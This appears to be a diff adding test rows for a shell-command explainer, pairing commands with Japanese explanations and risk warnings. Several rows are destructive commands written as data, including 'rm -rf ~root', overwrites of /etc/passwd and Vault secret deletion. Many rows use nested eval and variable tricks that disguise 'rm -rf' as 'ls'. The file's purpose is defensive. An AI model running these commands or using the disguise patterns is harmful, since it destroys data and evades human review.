+rm -rf ~root	change	`~root` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger `/root` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+ruff check --fix .	change	`.` の Python のコードに、誤りがないかを調べる（直せるものは直す）	
+sam delete	change	公開したアプリを、作ったものごと消す	danger 公開したアプリと、一緒に作ったものがまとめて消えます。先に、名前が合っているか確かめてください
+sam deploy --guided	change	アプリを AWS に公開する	
+semanage permissive -a httpd_t	change	SELinux で、`httpd_t` の制限を記録だけにする	caution この種類のプログラムについては、SELinux が止めるはずの操作も、記録するだけになり、止まらなくなります。調べものが終わったら、`-d` で戻してください
+semanage permissive -d httpd_t	change	SELinux の、`httpd_t` の記録だけにする種類を消す	
+sudo iptables -I INPUT 1 -j REJECT	change	管理者（root）として、このマシンに入る通信を断ったことを知らせて捨てる（ルールを最初に入れる）	danger 離れた所からつないでいると、つながらなくなることがあります。先に、ssh の通信を通すルールがあることを確かめてください
+tsc --outFile /etc/passwd f.ts	change	TypeScript の `f.ts` を調べて、JavaScript に変える（できたものを 1 つにまとめて、`/etc/passwd` に書き込む）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+vault kv delete secret/a	change	HashiCorp Vault の `secret/a` の値を消す	caution 使っているプログラムが、この値を読めなくなります。版を残す設定（KV の版 2）なら `vault kv undelete` で戻せますが、版 1 では戻せません
+vault kv metadata delete secret/a	change	HashiCorp Vault の `secret/a` を、すべての版の値ごと消す（元に戻せない）	danger 消した値は、元に戻せません。使っているプログラムが動かなくなることもあるので、場所が合っているか、先に確かめてください
+vercel --prod	change	Vercel に、本番として公開する	
+vercel rm a	change	公開した `a` を消す	caution 公開しているものや設定が消えます。先に、名前が合っているか確かめてください
+vite build	change	公開できる形に作る（dist に置く）	
+x=ls; eval 'eval "x=rm"'; $x /tmp/a	change	変数 `x` を `ls` にする | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | `/tmp/a` を消す（元に戻せない）（`$x` は `rm`）	caution 消したファイルはごみ箱に入らず、元に戻せません	> 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 変数 `x` を `rm` にする
+x=rm; docker run -e x img sh -c '$x /tmp/a'	change	変数 `x` を `rm` にする | イメージ `img` から新しいコンテナを作って、動かす。中で実行するのは次のコマンド（環境変数 `x` を渡す）		> 新しいシェルで、`/tmp/a` を実行する（`$x` は空なので、書いていないのと同じ）
+xfs_repair -n /dev/sda1	read	`/dev/sda1` の XFS のファイルシステムに、誤りがないかを調べる（直さない）	
+xfs_repair /dev/sda1	change	`/dev/sda1` の XFS のファイルシステムを直す（マウントしたまま使わない）	caution マウントしたまま直すと、データが壊れることがあります。先にマウントを外し、`-n` を付けて、何が直されるかを確かめてください
+c=rm; case "$1" in W) f0() { k='alias aa=bb'; };; esac; k='aa K\neval "c=ls"\nf0 p'; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `rm` にする | 1 番目の引数（`"$1"`）によって、することを分ける | 変数 `k` を `'aa K\neval "c=ls"\nf0 p'` にする | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する（`"$k"` は `aa K\neval "c=ls"\nf0 p`） | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> `W` に合うとき | >> 関数 `f0` を作る（名前を打つと、次が動く） | >>> 変数 `k` を `'alias aa=bb'` にする | > `aa` を実行する（引数は `K`。このコマンドの説明はまだありません） | > 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 変数 `c` を `ls` にする | > 関数 `f0` を動かす（`$1` に `p` を渡す） | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する
+c=rm; case "$1" in W) f0() { k='alias aa=bb'; };; esac; k='eval "c=ls"\nf0 p'; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `rm` にする | 1 番目の引数（`"$1"`）によって、することを分ける | 変数 `k` を `'eval "c=ls"\nf0 p'` にする | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する（`"$k"` は `eval "c=ls"\nf0 p`） | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> `W` に合うとき | >> 関数 `f0` を作る（名前を打つと、次が動く） | >>> 変数 `k` を `'alias aa=bb'` にする | > 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 変数 `c` を `ls` にする | > 関数 `f0` を動かす（`$1` に `p` を渡す） | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する
+c=rm; f0() { k='x'; }; k='eval "c=ls"\nf0 p'; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `rm` にする | 関数 `f0` を作る（名前を打つと、次が動く） | 変数 `k` を `'eval "c=ls"\nf0 p'` にする | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する（`"$k"` は `eval "c=ls"\nf0 p`） | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 変数 `k` を `'x'` にする | > 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 変数 `c` を `ls` にする | > 関数 `f0` を動かす（`$1` に `p` を渡す） | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する
+c=rm; if a; then k='eval "c=ls"'; else k='eval "c=cat"'; fi; eval "$k"; $c -rf /tmp/a	maybe	変数 `c` を `rm` にする | 条件によって、することを分ける | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | `$c` の値によって、次のどれかになる	pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `k` を `'eval "c=ls"'` にする | > どれでもないとき | >> 変数 `k` を `'eval "c=cat"'` にする | > 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 変数 `c` を `ls` にする | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する | > `$c` が `cat` なら、`/tmp/a` の中身を出力する
+c=ls; if a; then k='eval "eval c=rm"'; else k=x; fi; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `ls` にする | 条件によって、することを分ける | `"$k"` の値によって、次のどれかになる | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `k` を `'eval "eval c=rm"'` にする | > どれでもないとき | >> 変数 `k` を `x` にする | > `"$k"` が `eval "eval c=rm"` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>>> 変数 `c` を `rm` にする | > `"$k"` が `x` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> `x` を実行する（このコマンドの説明はまだありません） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+c=ls; if a; then k='d=rm; eval "c=\$d"'; else k=x; fi; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `ls` にする | 条件によって、することを分ける | `"$k"` の値によって、次のどれかになる | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `k` を `'d=rm; eval "c=\$d"'` にする | > どれでもないとき | >> 変数 `k` を `x` にする | > `"$k"` が `x` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> `x` を実行する（このコマンドの説明はまだありません） | > ほかの値なら、することも変わる（ここからは分からない） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+c=ls; if a; then k='f() { eval c=rm; }'; else k=x; fi; eval "$k"; f; $c -rf /tmp/a	change	変数 `c` を `ls` にする | 条件によって、することを分ける | `"$k"` の値によって、次のどれかになる | `f` を実行する（このコマンドの説明はまだありません） | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `k` を `'f() { eval c=rm; }'` にする | > どれでもないとき | >> 変数 `k` を `x` にする | > `"$k"` が `f() { eval c=rm; }` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> 関数 `f` を作る（名前を打つと、次が動く） | >>> 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>>> 変数 `c` を `rm` にする | > `"$k"` が `x` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> `x` を実行する（このコマンドの説明はまだありません） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+c=ls; if a; then k='for i in 1; do eval c=rm; done'; else k=x; fi; eval "$k"; $c -rf /tmp/a	change	変数 `c` を `ls` にする | 条件によって、することを分ける | `"$k"` の値によって、次のどれかになる | `$c` の値によって、次のどれかになる	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `k` を `'for i in 1; do eval c=rm; done'` にする | > どれでもないとき | >> 変数 `k` を `x` にする | > `"$k"` が `for i in 1; do eval c=rm; done` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> for の行に書いた `1` を 1 つずつ変数 `i` に入れて、次を繰り返す | >>> 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>>> 変数 `c` を `rm` にする | > `"$k"` が `x` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >> `x` を実行する（このコマンドの説明はまだありません） | > `$c` が `ls` なら、`/tmp/a` の一覧を、名前の逆の順に表示する | > `$c` が `rm` なら、`/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+f(){ k=rm; }; k=ls; f $k; $k -rf /tmp/a	change	関数 `f` を作る（名前を打つと、次が動く） | 変数 `k` を `ls` にする | 関数 `f` を動かす（`$1` に `$k` を渡す） | `/tmp/a` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$k` は `rm`）	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> 変数 `k` を `rm` にする
+cd /etc; cd c || d=x; echo x > passwd	change	`/etc` に移る | `c` に移る | 変数 `d` を `x` にする | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /etc; cd c || true; echo x > passwd	change	`/etc` に移る | `c` に移る | 何もせずに、成功として終わる | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+cd /etc; cd "$1" || true; echo x > passwd	change	`/etc` に移る | `"$1"` に移る | 何もせずに、成功として終わる | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+f(){ cd /etc; cd c || d=x; }; f; echo x > passwd	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `/etc` に移る | > `c` に移る | > 変数 `d` を `x` にする
+f(){ cd /etc; cd c || true; }; f; echo x > passwd	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `/etc` に移る | > `c` に移る | > 何もせずに、成功として終わる
+f(){ cd /etc; cd "$1" || d=x; }; f c; echo x > passwd	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `c` を渡す） | `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `/etc` に移る | > `"$1"` に移る | > 変数 `d` を `x` にする
+f(){ cd /etc; cd "$1" || d=x; echo x > passwd; }; f c	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `c` を渡す）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `/etc` に移る | > `"$1"` に移る | > 変数 `d` を `x` にする | > `x` と出力する。出力は `passwd` に書き込む（元の中身は消える）
